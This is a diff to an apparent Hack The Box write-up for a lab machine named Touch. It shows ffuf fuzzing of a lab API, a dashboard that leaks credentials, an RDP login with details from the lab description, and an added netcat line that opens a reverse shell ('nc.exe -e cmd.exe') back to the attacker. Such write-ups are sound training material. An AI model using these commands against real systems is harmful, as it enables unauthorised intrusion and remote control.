@@ -36,7 +36,7 @@ ffuf -u http://10.129.88.119:8443/FUZZ -w /usr/share/seclists/Discovery/Web-Cont
 
 ![](/uploads/HTB/Touch/HTB-Touch-path-fuzzing-1.png)
 
-First fuzz only found `/api` exist. Continue fuzzing from that API slug others 
+First fuzz only found `/api` exist. Continue fuzzing from that API slug others
 
 ```bash
 ffuf -u http://10.129.88.119:8443/api/FUZZ -w /usr/share/seclists/Discovery/Web-Content/common.txt -k -t 50 -mc all -fc 404,302
@@ -54,6 +54,16 @@ With the found serial, login to the web![](/uploads/HTB/Touch/HTB-Touch-DocReade
 
 There are 2 credentials of passport and printer on the dashboard. Attempt to RDP with those accounts
 
-RDP to machine with Passport Scanner credentials require **booking ref** and **last name**
+RDP to machine with Passport Scanner credentials require **booking ref** and **last name.** We are already provide in the description of the machine 
+
+> In the Layover machine, you uncovered a name and a booking confirmation code. Maybe they'll come in handy here? Jenny Crawford / KS7X2M
 
 ![](/uploads/HTB/Touch/HTB-Touch-web-RDP-Scanner.png)
+
+# **3. Root Shell**
+
+Setup a reverse shell back to my machine by loading nc.exe 
+
+```
+nc.exe -e cmd.exe <kali-ip> <kali-port>
+```
